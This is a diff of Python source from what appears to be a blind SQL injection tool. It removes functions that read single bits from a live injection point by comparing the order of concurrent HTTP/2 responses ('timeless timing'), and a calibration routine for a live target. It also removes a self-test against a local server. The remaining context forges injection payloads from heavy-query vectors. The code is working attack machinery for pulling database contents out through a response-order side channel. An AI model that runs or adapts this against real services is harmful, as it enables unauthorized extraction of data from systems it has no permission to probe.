@@ -920,17 +920,6 @@ def _forgeRequest(inferenceExpr, authority, vector=None):
     return _specToReq(spec, authority)
 
 
-def readBitLive(conn, condition, vector=None, votes=4, timeout=30):
-    """Read one boolean from the LIVE injection point by timeless timing. `condition` is the comparison
-    bisection injects (e.g. 'ORD(...)>64'). The condition request carries it at INFERENCE_MARKER, the
-    negation request carries its NULL-safe negation; with a heavy-query `vector` exactly one runs the heavy
-    work, so response order names the bit - no SLEEP. `vector` defaults to the current technique's vector
-    (rung 1, bare boolean natural delta); pass getHeavyVector() for rung 2. Returns True iff condition holds."""
-    reqCond = _forgeRequest(condition, conn.host, vector)
-    reqNeg = _forgeRequest(negateCondition(condition), conn.host, vector)
-    return readBit(conn, reqCond, reqNeg, votes=votes, timeout=timeout)
-
-
 def restoreClassicValue(value, classicVector):
     """Rebuild the payload `value` - forged from the tuned heavy (sentinel) vector - on top of `classicVector`,
     the time-based vector that was swapped out. Returns None when `value` carries no sentinels.
@@ -949,43 +938,3 @@ def restoreClassicValue(value, classicVector):
         return None
     forged = agent.suffixQuery(agent.prefixQuery(classicVector.replace(INFERENCE_MARKER, match.group(1))))
     return agent.payload(newValue=forged)
-
-
-def calibrateLive(conn, vector=None, trials=40, threshold=0.9, timeout=30, progress=None):
-    """Calibrate the live target using a KNOWN asymmetry: INFERENCE=1=1 runs the heavy branch, INFERENCE=1=0
-    stays cheap. On a concurrent backend the heavy request finishes last. Returns (usable, confidence,
-    status); below threshold the backend serializes or the delta is unreadable -> do NOT use the oracle.
-    Ad-hoc probing only - autoEngage() calibrates with the faithful, non-foldable predicates that
-    _calibrationConditions() builds, never with these constants."""
-    reqSlow = _forgeRequest("1=1", conn.host, vector)
-    reqFast = _forgeRequest("1=0", conn.host, vector)
-    return calibrate(conn, reqSlow, reqFast, trials=trials, threshold=threshold, timeout=timeout, progress=progress)
-
-
-if __name__ == "__main__":
-    # End-to-end self-test against a local h2 target that gates query cost on ?bit=/&cap= (scratchpad
-    # h2sqlserver.py): calibrate, then read a run of known bits and report accuracy.
-    import sys
-
-    host = sys.argv[1] if len(sys.argv) > 1 else "127.0.0.1"
-    port = int(sys.argv[2]) if len(sys.argv) > 2 else 8470
-    cap = int(sys.argv[3]) if len(sys.argv) > 3 else 8000
-
-    def req(bit):
-        return {"method": "GET", "path": "/sql?bit=%d&cap=%d" % (bit, cap), "authority": host}
-
-    conn = connect(host, port, None, 30)
-    usable, confidence, status = calibrate(conn, req(1), req(0), trials=40)
-    print("calibrate: usable=%s confidence=%.3f status=%s" % (usable, confidence, status))
-    if usable:
-        import itertools
-        # Read a run of known bits. reqCond carries the actual condition (truth=b -> req(b) runs heavy
-        # iff b=1); reqNeg carries the negation (truth=1-b -> req(1-b) runs heavy iff b=0). Exactly one
-        # runs heavy, so the pair resolves the bit both ways.
-        bits = list(itertools.islice(itertools.cycle([1, 0, 1, 1, 0, 0, 1, 0]), 24))
-        ok = 0
-        for b in bits:
-            got = readBit(conn, req(b), req(1 - b), votes=2, expectStatus=status)
-            ok += int(bool(got) == bool(b))
-        print("read %d/%d bits correctly" % (ok, len(bits)))
-    conn.close()
